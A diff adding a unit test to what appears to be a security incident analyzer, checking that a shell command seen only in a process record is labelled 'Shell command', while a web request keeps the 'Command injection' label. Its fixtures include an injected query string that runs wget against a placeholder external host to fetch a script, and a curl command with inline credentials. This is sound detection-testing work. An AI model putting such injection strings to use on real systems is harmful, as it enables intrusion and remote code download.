@@ -498,6 +498,25 @@ class IndicatorGroupsTest(unittest.TestCase):
                          [((1, 2), "ip", 2, 5, ["198.51.100.1", "203.0.113.9"]), ((2,), "url", 3, 3, ["http://example.org/a"])])
 
 
+class ShellCommandTest(unittest.TestCase):
+    def test_commands_only_seen_as_processes_are_not_called_injection(self):
+        # field digest v13: processes running curl through /bin/sh read "How it started: Command injection"; a process
+        # record shows a command that ran, not one injected through a request
+        from voyager.analyzers import incident
+        proc = json.dumps({"ID": "1764590000.1:4", "SYSCALL": {"exe": "/bin/sh", "pid": 7}, "EXECVE": {"argc": 3, "ARGV": [
+            "/bin/sh", "-c", "curl -s -u CORP\\jdoe:Winter2026x https://example.org/"]}})
+        req = f"GET /cgi-bin/x.cgi?q=a;wget%20http://{EXT}/x.sh HTTP/1.1"
+
+        def f(i, hits):
+            return {"id": f"d{i}", "rule": "web.cmd", "title": "Command injection", "source": "os", "t0": 100 * i,
+                    "t1": None, "count": len(hits), "sev": "high", "criterion": "", "detail": "", "hits": hits}
+        res = {"hits": [{"t": 100, "host": "app-01", "raw": proc}, {"t": 200, "host": "web-01", "raw": req}],
+               "findings": [f(1, [0]), f(2, [1])]}
+        steps = incident.build(res, set())["steps"]
+        self.assertEqual([s["f"]["title"] for s in steps], ["Shell command", "Command injection"])
+        self.assertEqual(res["findings"][0]["title"], "Command injection")      # the analyzer's own result is kept
+
+
 class SameEventsTest(unittest.TestCase):
     def test_steps_matching_the_same_events_say_so(self):
         # field digest: an IDS alert, a command and a credential were the same requests, told as one step leading to
